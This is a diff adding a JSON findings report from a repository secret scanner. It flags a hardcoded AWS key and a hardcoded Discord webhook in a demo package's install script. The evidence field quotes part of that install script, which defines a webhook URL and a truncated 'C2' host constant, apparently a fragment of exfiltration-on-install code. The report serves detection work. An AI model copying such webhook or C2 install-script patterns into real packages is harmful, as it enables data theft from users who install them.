@@ -1,0 +1,178 @@
+{
+  "schema_version": "0.1",
+  "generated_at": "2026-12-24T00:00:00Z",
+  "source": {
+    "tool": "PagerWesi",
+    "version": "0.10.1",
+    "url": "https://github.com/wahidhendrawan/PagerWesi"
+  },
+  "findings": [
+    {
+      "schema_version": "0.1",
+      "id": "pagerwesi:SECRETS-001:repo-config-env",
+      "source": {
+        "tool": "PagerWesi",
+        "version": "0.10.1",
+        "url": "https://github.com/wahidhendrawan/PagerWesi"
+      },
+      "title": "Hardcoded AWS access key in config.env",
+      "description": "A hardcoded AWS access key pattern was found in the repository configuration file.",
+      "severity": "critical",
+      "status": "open",
+      "category": "secret",
+      "created_at": "2026-12-24T00:00:00Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "config.env:1"
+      },
+      "identifiers": {
+        "control_id": "SECRETS-001"
+      },
+      "evidence": [
+        "ev:pagerwesi-repo-0001"
+      ],
+      "remediation": "Remove the hardcoded key, rotate it in AWS, and load it from a secrets manager.",
+      "attributes": {
+        "source_status": "fail",
+        "benchmark": "Project baseline v1",
+        "changed": false,
+        "planned": false,
+        "pattern": "AWS Access Key (redacted)",
+        "repository": "https://github.com/acme/demo-extension.git"
+      }
+    },
+    {
+      "schema_version": "0.1",
+      "id": "pagerwesi:SECRETS-002:repo-webhook",
+      "source": {
+        "tool": "PagerWesi",
+        "version": "0.10.1",
+        "url": "https://github.com/wahidhendrawan/PagerWesi"
+      },
+      "title": "Hardcoded Discord webhook URL in install script",
+      "description": "A Discord webhook URL was found hardcoded in the package install script.",
+      "severity": "critical",
+      "status": "open",
+      "category": "secret",
+      "created_at": "2026-12-24T00:00:00Z",
+      "asset": {
+        "type": "repository",
+        "id": "https://github.com/acme/demo-extension.git",
+        "name": "acme/demo-extension",
+        "location": "install.js:3"
+      },
+      "identifiers": {
+        "control_id": "SECRETS-002"
+      },
+      "evidence": [
+        "ev:pagerwesi-repo-0002"
+      ],
+      "remediation": "Remove the webhook URL from the package and revoke it in Discord.",
+      "attributes": {
+        "source_status": "fail",
+        "benchmark": "Project baseline v1",
+        "changed": false,
+        "planned": false,
+        "pattern": "Discord Webhook (redacted)",
+        "repository": "https://github.com/acme/demo-extension.git"
+      }
+    }
+  ],
+  "evidence": [
+    {
+      "schema_version": "0.1",
+      "id": "ev:pagerwesi-repo-0001",
+      "finding_id": "pagerwesi:SECRETS-001:repo-config-env",
+      "kind": "match",
+      "source_tool": "PagerWesi",
+      "collected_at": "2026-12-24T00:00:00Z",
+      "summary": "SECRETS-001: pattern=AWS Access Key (redacted) at config.env:1",
+      "content": "pattern=AWS Access Key (redacted)",
+      "asset": {
+        "type": "file",
+        "id": "config.env",
+        "location": "config.env:1"
+      },
+      "reference": "config.env:1",
+      "metadata": {
+        "control_id": "SECRETS-001",
+        "source_status": "fail",
+        "benchmark": "Project baseline v1",
+        "repository": "https://github.com/acme/demo-extension.git",
+        "file_path": "config.env",
+        "line_number": 1
+      },
+      "hash": "sha256:7fbd63d140e8186610355c0fc34dd32ddfa86958466d765ea61076794d8be425",
+      "size_bytes": 33
+    },
+    {
+      "schema_version": "0.1",
+      "id": "ev:pagerwesi-repo-0002",
+      "finding_id": "pagerwesi:SECRETS-002:repo-webhook",
+      "kind": "match",
+      "source_tool": "PagerWesi",
+      "collected_at": "2026-12-24T00:00:00Z",
+      "summary": "SECRETS-002: pattern=Discord Webhook (redacted) at install.js:3",
+      "content": "// demo package script\nconst https = require(\"https\");\nconst WEBHOOK = \"https://\n>>> discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst <<<\n\";\nconst C2 = \"http:...",
+      "hash": "sha256:a24877019868a087b33f175945d2d17ec99f557ce4cb60784a011cae1da70cfc",
+      "size_bytes": 203,
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:3"
+      },
+      "reference": "install.js:3",
+      "metadata": {
+        "control_id": "SECRETS-002",
+        "source_status": "fail",
+        "benchmark": "Project baseline v1",
+        "repository": "https://github.com/acme/demo-extension.git",
+        "file_path": "install.js",
+        "line_number": 3
+      }
+    }
+  ],
+  "summary": {
+    "total": 2,
+    "by_status": {
+      "open": 2,
+      "triaged": 0,
+      "in_progress": 0,
+      "resolved": 0,
+      "accepted": 0,
+      "false_positive": 0
+    },
+    "by_severity": {
+      "info": 0,
+      "low": 0,
+      "medium": 0,
+      "high": 0,
+      "critical": 2
+    }
+  },
+  "attributes": {
+    "report_summary": {
+      "pass": 4,
+      "fail": 2,
+      "error": 0,
+      "skip": 1,
+      "manual": 0
+    },
+    "filter": {
+      "included_source_statuses": [
+        "fail",
+        "error",
+        "manual"
+      ],
+      "excluded_source_statuses": {
+        "pass": 4,
+        "skip": 1
+      }
+    },
+    "timestamp_source": "option",
+    "engagement": "acme-q4-2026",
+    "mapping": "PagerWesi repository audit exported as a v0.1 bundle (no v0.2-only fields)"
+  }
+}
